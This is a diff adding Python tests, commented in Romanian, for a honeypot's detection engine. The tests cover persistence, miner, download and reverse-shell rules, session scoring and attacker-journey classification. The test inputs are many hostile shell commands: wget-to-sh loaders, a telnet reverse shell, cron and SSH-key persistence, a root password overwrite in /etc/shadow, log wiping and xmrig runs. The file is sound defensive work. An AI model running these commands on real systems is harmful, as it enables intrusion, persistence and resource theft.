+                 "cat /etc/rc.local", "cat ~/.ssh/authorized_keys", "grep root /etc/crontab > /tmp/x"):
+        verdict = check_event(command(text))
+        assert (verdict.rule, verdict.score) == ("persistence_check", 6), text
+    # scrie: persistenta (45)
+    for text, rule in (("(crontab -l; echo '* * * * * /tmp/x') | crontab -", "cron_persistence"),
+                       ("crontab /tmp/c", "cron_persistence"), ("crontab -r", "cron_persistence"),
+                       ("echo '* * * * * root /tmp/x' >> /etc/crontab", "cron_persistence"),
+                       ("cat x > /etc/cron.d/bot 2>/dev/null", "cron_persistence"),
+                       ("echo k >> ~/.ssh/authorized_keys", "ssh_key_persistence"),
+                       ("chattr -ia .ssh/authorized_keys", "ssh_key_persistence"),
+                       ("echo /tmp/x >> /etc/rc.local", "boot_persistence"),
+                       ("cp bot /etc/init.d/bot", "boot_persistence"), ("update-rc.d bot defaults", "boot_persistence"),
+                       ("sudo systemctl enable bot", "service_persistence"),
+                       ("wget -O /etc/systemd/system/x.service http://a/x", "service_persistence")):
+        verdict = check_event(command(text))
+        assert (verdict.rule, verdict.score) == (rule, 45), text
+    # ruleaza un script din init.d (nu scrie unul nou): nu e persistenta
+    assert check_persistence("/etc/init.d/iptables stop").rule is None
+    assert check_event(command("systemctl status sshd")).rule is None
+    for rule in ("boot_persistence", "service_persistence", "persistence_check"):
+        assert technique_for(rule) is not None and recommend(rule) != DEFAULT_RECOMMENDATION, rule
+    # etapa "persistence" a sesiunii: aceeasi verificare
+    def stages(text):
+        later = {**command(text), "session_id": "s1", "timestamp": "2026-11-17T10:00:05.000Z"}
+        return session_summary("s1", [login("root", "root", True, 0), later])["stages"]
+    assert "commands" in stages("crontab -l")
+    assert "persistence" not in stages("crontab -l")
+    assert "persistence" in stages("echo x | crontab -")
+    assert "persistence" in stages("systemctl enable bot")
+
+
+def test_miners_and_new_accounts():
+    for text in ("./xmrig -o stratum+tcp://pool.example:3333 -u wallet", "nohup ./minerd &",
+                 "/tmp/.x/kworker --donate-level 1 -o pool:443", "cd /tmp && ./cpuminer -a sha256d"):
+        verdict = check_event(command(text))
+        assert (verdict.rule, severity(command(text))) == ("cryptominer", "CRITICAL"), text
+    # opreste minerul altuia: competitor, nu miner
+    assert check_event(command("pkill -f xmrig")).rule == "competitor_check"
+    assert check_event(command("ps aux | grep xmrig")).rule == "competitor_check"
+    for text in ("useradd -o -u 0 -g 0 -M sys", "sudo adduser backup", "/usr/sbin/useradd x"):
+        assert check_event(command(text)).rule == "account_create", text
+    assert check_event(command("cat /etc/passwd | grep useradd")).rule == "read_passwd"   # doar un cuvant
+    assert check_event(command("usermod -aG sudo x")).rule == "password_change"
+    assert check_event(command("ftpget 1.2.3.4 bot bot")).rule == "download_command"
+    assert technique_for("cryptominer")[0] == "T1496" and technique_for("account_create")[0] == "T1136.001"
+
+
+def test_variables_are_expanded():
+    assert unobfuscate("a=wg;b=et;$a$b http://x") == "a=wg;b=et;wget http://x"
+    assert unobfuscate("a=wg;b=${a}et;$b x") == "a=wg;b=wget;wget x"            # doua treceri
+    assert unobfuscate("a='cu';b=\"rl\";${a}${b} -s x|sh") == "a=cu;b=rl;curl -s x|sh"
+    assert unobfuscate("cd $HOME; ls $1") == "cd $HOME; ls "                     # nedefinita: ramane
+    verdict = check_event(command("a=wg;b=et;$a$b http://203.0.113.5/x"))
+    assert verdict.rule == "download_command" and verdict.details["decoded"] is True
+    hidden = check_event(command("u=c;v=url;$u$v -s 203.0.113.5|s$IFS"))
+    assert hidden.rule == "download_command"
+    # o valoare folosita de 10.000 de ori nu umfla textul peste MAX_GROWTH
+    text = "a=" + "x" * 200 + ";" + "$a" * 10000
+    assert len(expand_variables(text)) <= len(text) + MAX_GROWTH
+
+
+def test_ipv6_zone_is_rejected():
+    good = full(ip="2001:db8::1")
+    assert validate_event(good)[1] is None
+    assert validate_event(full(ip="fe80::1%eth0")) == (None, "bad:source_ip")
+    # randuri vechi, salvate inainte de validare: nu ajung in firewall
+    ips = [("fe80::1%eth0", 60), ("203.0.113.9", 50), ("2001:db8::1", 45), ("nu-e-ip", 40)]
+    assert format_blocklist(ips) == "203.0.113.9\n2001:db8::1"
+    assert "%" not in format_blocklist(ips, "nftables") and "fe80" not in format_blocklist(ips, "fail2ban")
+
+
+def test_session_score():
+    def alerts(session, *rules_and_points):
+        return [{"session_id": session, "rule": rule, "score": points,
+                 "timestamp": "2026-11-17T10:00:00Z", "alert_id": f"{session}-{n}"}
+                for n, (rule, points) in enumerate(rules_and_points)]
+    # whoami de 8 ori: suma ar fi 48 (CRITICAL), sesiunea e LOW
+    assert session_score(alerts("s", *[("user_discovery", 6)] * 8)) == 6
+    # regulile mici se aduna o singura data si raman cel mult HIGH
+    small = alerts("s", ("user_discovery", 6), ("system_discovery", 6), ("hardware_discovery", 8),
+                   ("busybox_probe", 8), ("read_passwd", 25), ("read_passwd", 25))
+    assert session_score(small) == 44 and score_to_severity(44) == "HIGH"
+    assert session_score(alerts("s", ("login_success", 45))) == 25                    # HIGH, nu CRITICAL
+    assert session_score(alerts("s", ("brute_force", 50))) == 44
+    assert session_score(alerts("s", ("reverse_shell", 50), ("login_success", 45))) == 50
+    assert session_score(alerts("s", ("download_attempt", 40), ("make_executable", 20))) == 45
+    # tarpit: 13 atingeri, fiecare alta conexiune -> LOW, nu HIGH ca suma (26)
+    probes = [alert for n in range(13) for alert in alerts(f"p{n}", ("port_probe", 2))]
+    assert worst_session(probes)[0] == 2 and sum(a["score"] for a in probes) == 26
+    # scorul IP-ului = cea mai grava sesiune; sesiunile vechi expira
+    mixed = alerts("old", ("reverse_shell", 50)) + alerts("new", ("user_discovery", 6))
+    mixed[0]["timestamp"] = "2026-09-01T10:00:00Z"
+    assert worst_session(mixed) == (50, "old")
+    assert worst_session(mixed, since=datetime(2026, 10, 18, tzinfo=timezone.utc)) == (6, "new")
+    assert worst_session([]) == (0, None)
+    # in fisa atacatorului
+    profile = attacker_profile("1.2.3.4", [], mixed, {"count": 2, "score": 56, "max_score": 50, "rules": []},
+                               now=datetime(2026, 11, 17, tzinfo=timezone.utc))
+    assert (profile["session_score"], profile["session_severity"], profile["worst_session_id"]) == (6, "LOW", "new")
+    assert profile["overall_severity"] == "CRITICAL"   # suma ramane la fel (blocklist-ul din baza)
+
+
+def test_command_counts():
+    start = datetime(2026, 11, 17, 10, 0, tzinfo=timezone.utc)
+    events = [full(credentials={"username": "root", "password": "root", "success": True}, when=start)]
+    events += [full(event_type="command_exec", when=start + timedelta(seconds=n),
+                    payload_details={"command": "cd  /tmp" if n % 2 else "id"}) for n in range(1, 81)]
+    events += [full(event_type="command_exec", when=start + timedelta(seconds=100 + n),
+                    payload_details={"command": f"echo {n}"}) for n in range(150)]
+    summary = session_summary("s", events)
+    counts = summary["command_counts"]
+    assert counts["id"] == 40 and counts["cd /tmp"] == 40 and len(counts) == COUNT_LIMIT
+    assert summary["command_count"] == 230
+
+
+def test_one_command_many_rules():
+    verdict = check_event(command("cd /tmp; wget http://198.51.100.1/x.arm7; chmod +x x.arm7; ./x.arm7",
+                                  "http://198.51.100.1/x.arm7"))
+    assert verdict.rule == "download_attempt"
+    assert verdict.details["also"] == ["make_executable", "download_command"]
+    # in scorul pe sesiune: descarcare + executabil, din aceeasi alerta = CRITICAL
+    alert = {"session_id": "s", "rule": verdict.rule, "score": verdict.score, "details": verdict.details}
+    assert session_score([alert]) == 45
+    assert "also" not in check_event(command("uname -a")).details
+    view = alert_view(build_alert(command("wget x; chmod +x x"), check_event(command("wget x; chmod +x x"))),
+                      command("wget x; chmod +x x"))
+    assert view["alert_reason"] == "descarcare (wget): wget x; chmod +x x"
+
+
+def test_report_and_threshold_tuning():
+    import tune_thresholds
+    from reports import cell
+    start = datetime(2026, 11, 17, 10, 0, tzinfo=timezone.utc)
+    root = {"username": "root", "password": "root", "success": True}
+    bot = [full(ip="203.0.113.7", when=start, credentials=root),
+           full(event_type="command_exec", ip="203.0.113.7", when=start + timedelta(seconds=1),
+                payload_details={"command": "cd /tmp; wget http://198.51.100.1/x.arm7; chmod +x x.arm7",
+                                 "extracted_url": "http://198.51.100.1/x.arm7"})]
+    curious = [full(event_type="command_exec", ip="198.51.100.50", when=start + timedelta(seconds=n),
+                    payload_details={"command": "whoami"}) for n in range(8)]
+    with tempfile.TemporaryDirectory() as folder:
+        journal = os.path.join(folder, "received_events.jsonl")
+        with open(journal, "w", encoding="utf-8") as f:
+            for event in bot + curious + [bot[0]]:          # o linie dublata (lot retrimis)
+                f.write(json.dumps(event) + "\n")
+            f.write("{stricat\n")
+        result = tune_thresholds.analyze(tune_thresholds.read_journal(journal))
+    assert result["events"] == 10 and result["alerts"] == 10 and result["sessions"] == 2
+    # whoami x8: suma 48 = CRITICAL, sesiunea 6 = LOW; botul: login (25) + descarca-si-ruleaza (45)
+    assert result["ips_by_sum"]["CRITICAL"] == 2
+    assert result["ips_by_worst_session"] == {"CRITICAL": 1, "HIGH": 0, "MEDIUM": 0, "LOW": 1}
+    assert result["critical_sessions_percent"] == 50.0
+    assert result["blocklist_now"] == 2 and result["blocklist_by_session"] == 1
+    assert dict(result["rules_in_critical_sessions"]) == {"login_success": 1, "download_attempt": 1,
+                                                          "make_executable": 1, "download_command": 1}
+
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    engine.ingest(bot + curious)
+    report = engine.report()
+    assert report.startswith("# Raport honeypot") and "| regula | alerte |" in report
+    assert "| afla cu ce cont a intrat | 8 |" in report and "IP-uri in blocklist: **2**" in report
+    assert cell("a|b\nc`d") == "a\\|b c'd"   # textul atacatorului nu strica tabelul
+
+
+def test_intel_results_stay_in_memory():
+    from intel import IntelStore, MAX_TEXT
+    store = IntelStore(max_items=3)
+    now = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+    good = {"kind": "ip", "value": "45.155.205.233",
+            "sources": {"abuseipdb": {"score": 100, "reports": 523}, "lists": {"firehol_level1": True},
+                        "greynoise": {"classification": "malicious", "tags": ["SSH Bruteforcer", {"x": 1}]},
+                        "otx": {"pulses": "x" * 5000}}}
+    bad = [{"kind": "ip", "value": "192.168.1.5", "sources": {}},           # privat: nu se cauta
+           {"kind": "ip", "value": "fe80::1%eth0", "sources": {}},
+           {"kind": "file", "value": "x", "sources": {}},
+           {"kind": "ip", "value": "8.8.8.8", "sources": {"Rau Nume": {}}},
+           {"kind": "ip", "value": "8.8.4.4", "sources": {"a": "nu e dict"}}, "nu e dict"]
+    assert store.merge([good] + bad, now) == (1, 6)
+    saved = store.get("ip", "45.155.205.233")["sources"]
+    assert saved["greynoise"]["tags"] == ["SSH Bruteforcer"] and len(saved["otx"]["pulses"]) == MAX_TEXT
+    # ce e de cautat: nimic cautat azi; dupa 24 de ore, din nou
+    candidates = [{"kind": "ip", "value": "45.155.205.233"}, {"kind": "ip", "value": "10.0.0.1"},
+                  {"kind": "url", "value": "http://45.155.205.233/x.arm7"}, {"kind": "ip", "value": "45.155.205.233"}]
+    assert store.pending(candidates, now) == [{"kind": "url", "value": "http://45.155.205.233/x.arm7"}]
+    assert len(store.pending(candidates, now + timedelta(hours=25))) == 2
+    # memoria e marginita: cele mai vechi pleaca
+    for n in range(4):
+        store.merge([{"kind": "url", "value": f"http://a/{n}", "sources": {}}], now)
+    assert store.get("ip", "45.155.205.233") is None and len(store.items) == 3
+
+    # in engine: scanerul confirmat (FCrDNS) iese din blocklist si e "benign" in fisa lui
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    when = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+    root = {"username": "root", "password": "root", "success": True}
+    engine.ingest([full(ip="45.155.205.233", when=when, credentials=root),
+                   full(ip="80.82.77.33", when=when, credentials=root),
+                   full(ip="192.168.1.9", when=when, credentials=root)])
+    pending = engine.intel_pending(10)
+    assert [item["value"] for item in pending] == ["45.155.205.233", "80.82.77.33"]   # fara IP-ul privat
+    assert pending[0]["block"] is True and pending[0]["rules"] == ["login_success"]
+    shodan = {"kind": "ip", "value": "80.82.77.33",
+              "sources": {"fcrdns": {"hostname": "sky.census.shodan.io", "verified": True, "actor": "shodan"}}}
+    assert engine.intel_results([shodan]) == (1, 0)
+    assert [ip for ip, _ in engine.blocklist()] == ["45.155.205.233", "192.168.1.9"]
+    profile = engine.attacker("80.82.77.33")
+    assert (profile["classification"], profile["actor"]) == ("benign", "shodan")
+    assert profile["intel"]["benign_actor"] == "shodan" and profile["intel"]["listed_in"] == []
+    assert engine.attacker("45.155.205.233")["intel"] is None
+    # GreyNoise "benign" conteaza la fel; "malicious" nu
+    from intel import benign_actor
+    assert benign_actor({"greynoise": {"classification": "benign", "name": "Shadowserver"}}) == "Shadowserver"
+    assert benign_actor({"greynoise": {"classification": "malicious", "name": "unknown"}}) is None
+    assert benign_actor({"fcrdns": {"verified": False, "actor": "shodan"}}) is None
+
+
 def storage_order(attack, tricky, other_format):
     """Ordinea in care engine-ul le-a salvat, cu event_id-urile date de validare."""
     return [validate_event(e)[0] for e in attack + [tricky, other_format]]
+
+
+def test_tool_checks_are_not_downloads():
+    # din sesiuni Telnet reale (shell-attack-evolution-dataset, 2024): botul intreaba ce unelte exista
+    probe = r'(/bin/busybox wget --help||wget --help)&&echo -e "\x57\x47\x45\x54"||(/bin/busybox ftpget --help||ftpget --help)'
+    assert check_event(command(probe)).rule != "download_command"
+    assert check_event(command("which wget curl tftp")).rule != "download_command"
+    assert check_event(command("command -v wget")).rule != "download_command"
+    assert check_event(command("tftp; wget; /bin/busybox TIEES")).rule != "download_command"
+    assert not is_download("tftp; wget; /bin/busybox TIEES", {})
+    assert check_event(command("cd /tmp; wget 1.2.3.4/x")).rule == "download_command"
+    assert check_event(command("wget --help; busybox wget 1.2.3.4/x")).rule == "download_command"
+    assert check_event(command('echo "wget 1.2.3.4/x" | sh')).rule == "download_command"
+    assert check_event(command("for a in x y; do wget 1.2.3.4/$a; done")).rule == "download_command"
+    assert not is_download(probe, {}) and is_download("busybox wget 1.2.3.4/x", {})
+
+
+def test_cowrie_import():
+    from cowrie_import import Converter, convert_files
+    cowrie = [
+        {"eventid": "cowrie.session.connect", "session": "a1b2", "src_ip": "45.1.2.3", "src_port": 40000,
+         "dst_port": 23, "protocol": "telnet", "timestamp": "2024-03-01T10:00:00.123456Z"},
+        {"eventid": "cowrie.login.success", "session": "a1b2", "src_ip": "45.1.2.3", "username": "root",
+         "password": "vizxv", "timestamp": "2024-03-01T10:00:01.000000Z"},
+        {"eventid": "cowrie.command.input", "session": "a1b2", "src_ip": "45.1.2.3",
+         "input": "cd /tmp; wget http://1.2.3.4/x.sh; sh x.sh", "timestamp": "2024-03-01T10:00:02Z"},
+        {"eventid": "cowrie.session.closed", "session": "a1b2", "src_ip": "45.1.2.3", "timestamp": "2024-03-01T10:00:03Z"},
+    ]
+    converter = Converter()
+    connect, login, cmd, closed = [converter.convert(record) for record in cowrie]
+    assert connect is None and closed is None
+    assert login["protocol"] == "TELNET" and login["session_id"] == "a1b2"
+    assert login["credentials"] == {"username": "root", "password": "vizxv", "success": True}
+    assert cmd["payload_details"]["extracted_url"] == "http://1.2.3.4/x.sh"
+    assert cmd["timestamp"] == "2024-03-01T10:00:02.000Z"
+    assert all(validate_event(event)[1] is None for event in (login, cmd))
+
+    tshark = {"info": "userlogin", "tshark": "login attempt [b'root'/b\"it's\"] failed", "src_host": "103.71.21.178",
+              "src_port": "51243", "dst_port": "23", "protocol": "telnet", "timestamp": "2024-03-01 16:50:49.045123"}
+    failed = converter.convert(tshark)
+    assert failed["credentials"] == {"username": "root", "password": "it's", "success": False}
+    same = converter.convert(dict(tshark, info="command.input", tshark="uname -a"))
+    assert same["session_id"] == failed["session_id"] and same["payload_details"]["command"] == "uname -a"
+    assert converter.convert({"info": "userlogin", "tshark": "stricat", "timestamp": "2024-03-01 10:00:00"}) is None
+    assert converter.convert({"eventid": "cowrie.command.input", "timestamp": "stricat"}) is None
+
+    with tempfile.TemporaryDirectory() as folder:
+        path = os.path.join(folder, "cowrie.json")
+        with open(path, "w", encoding="utf-8") as f:
+            for record in cowrie:
+                f.write(json.dumps(record) + "\n")
+            f.write("{stricat\n")
+            f.write(json.dumps({"eventid": "cowrie.login.success", "src_ip": "nu-e-ip",
+                                "timestamp": "2024-03-01T10:00:00Z"}) + "\n")
+        assert [event["event_type"] for event in convert_files([path])] == ["login_attempt", "command_exec"]
+
+
+def test_journey_typology():
+    from journey import RULE_MOVES, MOVES, assess
+    from filters import PERSISTENCE_RULES
+    from texts import MOVE_LABELS
+    h = "198.51.100.9"
+    # scenariile atacatorului (simularea red team): fiecare lista = comenzile unui IP, din toate sesiunile lui
+    cases = [
+        ([f"cd /tmp || cd /var/run; wget http://{h}/bins.sh; chmod 777 bins.sh; sh bins.sh"], "botnet_loader", "CRITICAL"),
+        ([f"cd /tmp; wget -qO- http://{h}/x.sh | sh"], "botnet_loader", "CRITICAL"),
+        ([f"cd /tmp; wget http://{h}/x", "cd /tmp; chmod +x x; ./x"], "botnet_loader", "CRITICAL"),
+        ([f"cd /tmp; $(echo vfds | tr a-y b-z) {h}/x -O k; sh k"], "botnet_loader", "CRITICAL"),
+        (["echo '::respawn:/tmp/kworker' >> /etc/inittab"], "persistence", "CRITICAL"),
+        (["cd /tmp; ./kworker -o 203.0.113.5:3333 -u 48ab9fQ -p x -k --cpu-max-threads-hint=75 &"],
+         "cryptominer", "CRITICAL"),
+        (["telnet 203.0.113.5 4444 | /bin/sh | telnet 203.0.113.5 4445"], "remote_control", "CRITICAL"),
+        (["sed -i 's/^root:[^:]*:/root:$1$xyz$abcdefgh:/' /etc/shadow"], "persistence", "CRITICAL"),
+        (["killall -9 syslogd klogd; ln -sf /dev/null ~/.ash_history; export HISTSIZE=0"], "covers_tracks", "HIGH"),
+        (["killall -9 mirai sora kinsing; pkill -f xmrig"], "competitor_killer", "HIGH"),
+        (["cat /etc/hostapd.conf"], "data_thief", "HIGH"),
+        (["whoami"] * 8, "recon", "LOW"),
+        (["cd /tmp", "ls -la"], "no_goal", "LOW"),
+        # Telnet real (2024): amprenta masinii, verificarea uneltelor, loader-ul care scrie binarul cu echo
+        (["enable", "system", "shell", "sh", "/bin/busybox ECCHI", r'echo -e "\x6b\x61\x6d\x69"'], "recon", "LOW"),
+        ([r'(/bin/busybox wget --help||wget --help)&&echo -e "\x57\x47\x45\x54"'], "recon", "LOW"),
+        # backtick-ul din bucla nu ascunde nimic, nici octetul \x60 (`) din binarul scris cu echo
+        (["for p in `cat /proc/mounts|grep tmpfs|cut -d ' ' -f 2`;do cat $SHELL >$p/.a&&cd $p;rm .a;done",
+          r"/bin/busybox echo -en '\x6b\x00\x60\x69' > .s"], "recon", "LOW"),
+        ([r"echo -ne '\x7f\x45\x4c\x46\x01\x01\x01' > .f", "./.f telnet.x86"], "botnet_loader", "CRITICAL"),
+    ]
+    for commands, kind, level in cases:
+        result = assess(commands)
+        assert (result["type"], result["typology_severity"]) == (kind, level), (commands, result)
+        assert result["severity"] == max(result["rules_severity"], level, key=["NONE", "LOW", "MEDIUM", "HIGH",
+                                                                                 "CRITICAL"].index)
+    # whoami x8: regulile vechi, fara login si fiecare o data, dau tot LOW
+    assert assess(["whoami"] * 8)["rules_severity"] == "LOW"
+    assert assess([f"cd /tmp; wget http://{h}/x; chmod +x x; ./x"])["moves"] == ["get", "run"]
+    # o regula redenumita in filters.py nu trebuie sa dispara in tacere din parcurs
+    known = ({rule for _, _, rule in COMMAND_PATTERNS + COMMAND_WORDS + COMMAND_NAMES} | PERSISTENCE_RULES
+             | {"persistence_check", "competitor_check", "honeytoken_read", "download_attempt"})
+    assert set(RULE_MOVES) <= known and set(RULE_MOVES.values()) <= set(MOVES) == set(MOVE_LABELS)
+
+
+def test_journey_hybrid_and_training():
+    import label_journeys
+    from journey import hybrid_level, fit_table, labeled_levels, level_of, load_weights
+    assert hybrid_level(1, 4) == 4 and hybrid_level(3, 1) == 3     # fara tabel: cel mai mare dintre cele doua
+    assert hybrid_level(2, 1, {"table": {"2,1": 1}}) == 1 and hybrid_level(2, 3, {"table": {"2,1": 1}}) == 3
+    assert [level_of(x) for x in ("high", 4, "2", "", "foarte", 9)] == [3, 4, 2, None, None, None]
+    table, counts = fit_table([(2, 1, 1)] * 4 + [(2, 1, 2)] * 2 + [(0, 4, 4)] * 2, min_samples=5)
+    assert table == {"2,1": 1} and counts["0,4"] == [0, 0, 0, 0, 2]
+
+    # whoami = LOW (6p); whoami + uname = MEDIUM (12p); tipologia: recunoastere (LOW) la amandoua
+    rows = ([{"commands": ["whoami", "uname -a"], "label": "LOW"}] * 3 + [{"commands": ["whoami"], "label": "none"}] * 3
+            + [{"commands": [], "label": "HIGH"}, {"commands": ["id"], "label": ""}])
+    assert len(labeled_levels(rows)) == 6
+    with tempfile.TemporaryDirectory() as folder:
+        labeled = os.path.join(folder, "etichetate.jsonl")
+        out = os.path.join(folder, "journey_weights.json")
+        with open(labeled, "w", encoding="utf-8") as f:
+            for row in rows:
+                f.write(json.dumps(row) + "\n")
+            f.write("{stricat\n")
+        assert label_journeys.train_file(labeled, out, min_samples=3) == 0
+        weights = load_weights(out)
+        assert weights["samples"] == 6 and weights["table"] == {"1,1": 0, "2,1": 1}
+        assert hybrid_level(2, 1, weights) == 1
+        for bad in ("{stricat", json.dumps({"table": {"9,1": 2}}), json.dumps({"table": {"1,1": True}}),
+                    json.dumps({"table": []}), json.dumps([1, 2])):
+            with open(out, "w", encoding="utf-8") as f:
+                f.write(bad)
+            assert load_weights(out) is None, bad
+        assert load_weights(os.path.join(folder, "lipseste.json")) is None
+        with open(labeled, "w", encoding="utf-8") as f:
+            f.write(json.dumps({"commands": ["id"], "label": ""}) + "\n")
+        assert label_journeys.train_file(labeled, out) == 1
+
+    start = datetime(2026, 11, 17, 10, 0, tzinfo=timezone.utc)
+
+    def run(ip, text, n, url=""):
+        return full(event_type="command_exec", ip=ip, when=start + timedelta(seconds=n),
+                    payload_details={"command": text, "extracted_url": url})
+    # acelasi botnet de pe doua IP-uri (alt server) = un singur rand; intai cele unde vechiul si tipologia difera
+    events = [run("203.0.113.1", "cd /tmp; wget http://198.51.100.1/x.arm7; chmod +x x.arm7; ./x.arm7", 1,
+                  "http://198.51.100.1/x.arm7"),
+              run("203.0.113.2", "cd /tmp; wget http://198.51.100.2/x.arm7; chmod +x x.arm7; ./x.arm7", 2,
+                  "http://198.51.100.2/x.arm7"),
+              run("203.0.113.3", "cd /tmp; $(echo vfds | tr a-y b-z) 198.51.100.9/x -O k; sh k", 3),
+              full(ip="203.0.113.4", when=start)]
+    rows = label_journeys.export_rows(events)
+    assert [(row["ips"], row["type"], row["rules_severity"], row["typology_severity"]) for row in rows] == [
+        (1, "botnet_loader", "NONE", "CRITICAL"), (2, "botnet_loader", "CRITICAL", "CRITICAL")]
+    assert rows[1]["example_ips"] == ["203.0.113.1", "203.0.113.2"] and rows[0]["label"] == ""
+
+
+def test_journey_in_profile_and_engine():
+    import tune_thresholds
+    from journey import summarize
+    from texts import JOURNEY_TYPE_LABELS
+    start = datetime(2026, 11, 17, 10, 0, tzinfo=timezone.utc)
+    root = {"username": "root", "password": "root", "success": True}
+    bot, curious, quiet = "203.0.113.7", "198.51.100.50", "192.0.2.9"
+    events = [full(ip=bot, when=start, credentials=root),
+              full(event_type="command_exec", ip=bot, when=start + timedelta(seconds=1),
+                   payload_details={"command": "cd /tmp; wget http://198.51.100.1/x.arm7",
+                                    "extracted_url": "http://198.51.100.1/x.arm7"}),
+              full(event_type="command_exec", ip=bot, when=start + timedelta(seconds=2),
+                   payload_details={"command": "./x.arm7 telnet"}),
+              full(ip=curious, when=start, credentials=root),
+              full(event_type="command_exec", ip=curious, when=start + timedelta(seconds=3),
+                   payload_details={"command": "uname -a"}),
+              full(ip=quiet, when=start, credentials=root)]
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    engine.ingest(events)
+    profile = engine.attacker(bot)
+    # descarca si ruleaza fara chmod: scorul pe sesiune ramane HIGH, parcursul il vede
+    assert profile["session_severity"] == "HIGH"
+    assert (profile["journey"]["type"], profile["journey"]["severity"], profile["journey"]["moves"]) == (
+        "botnet_loader", "CRITICAL", ["get", "run"])
+    view = present_stages(profile)["journey"]
+    assert view["type_label"] == JOURNEY_TYPE_LABELS["botnet_loader"]
+    assert view["move_labels"] == ["aduce o unealta", "o ruleaza"]
+    assert present_stages(engine.attacker(quiet))["journey"] is None   # doar login, nicio comanda
+    rows = engine.journeys()
+    assert [row["ip"] for row in rows] == [bot, curious]
+    spread = summarize(rows)
+    assert spread["hybrid"]["CRITICAL"] == 1 and spread["typology"]["LOW"] == 1
+    assert spread["types"] == {"botnet_loader": 1, "recon": 1}
+    with tempfile.TemporaryDirectory() as folder:
+        journal = os.path.join(folder, "received_events.jsonl")
+        with open(journal, "w", encoding="utf-8") as f:
+            for event in events:
+                f.write(json.dumps(event) + "\n")
+        result = tune_thresholds.analyze(tune_thresholds.read_journal(journal))
+    assert result["journeys"]["hybrid"] == spread["hybrid"] and result["journeys"]["types"] == spread["types"]
 
 
 if __name__ == "__main__":
@@ -933,7 +1764,22 @@ if __name__ == "__main__":
         test_honeytoken_alerts_are_tagged, test_correlation_links_honeytoken_reader_and_user,
         test_session_keeps_usernames, test_honeytokens_match_the_agent, test_ready_for_the_database,
         test_sqlite_storage, test_rebuild_from_journal, test_database_reads_match_a_simple_count,
+        test_new_command_rules, test_hidden_commands_are_revealed, test_attacker_text_cannot_slow_us,
+        test_php_cgi_exploit_and_tool_tags, test_honeypot_probe_logins, test_known_bots_are_tagged,
+        test_tarpit_payload_is_checked, test_distributed_brute_force, test_session_speed_and_pace,
+        test_script_fingerprint, test_same_subnet_link, test_incidents_group_alerts,
+        test_known_scanners_are_benign, test_attacker_returns_after_long_pause, test_nodes_and_downloads,
+        test_metrics_for_prometheus, test_every_new_rule_is_complete,
+        test_persistence_needs_a_write, test_miners_and_new_accounts, test_variables_are_expanded,
+        test_ipv6_zone_is_rejected, test_session_score, test_command_counts, test_one_command_many_rules,
+        test_report_and_threshold_tuning, test_intel_results_stay_in_memory,
+        test_tool_checks_are_not_downloads, test_cowrie_import, test_journey_typology,
+        test_journey_hybrid_and_training, test_journey_in_profile_and_engine,
     ]
+    # un test scris, dar uitat in lista de mai sus, nu ruleaza nici in CI: verificam
+    forgotten = [name for name, item in globals().items() if name.startswith("test_") and callable(item)
+                 and item not in tests]
+    assert not forgotten, f"teste care nu sunt in lista: {forgotten}"
     for test in tests:
         test()
         print(f"OK  {test.__name__}")
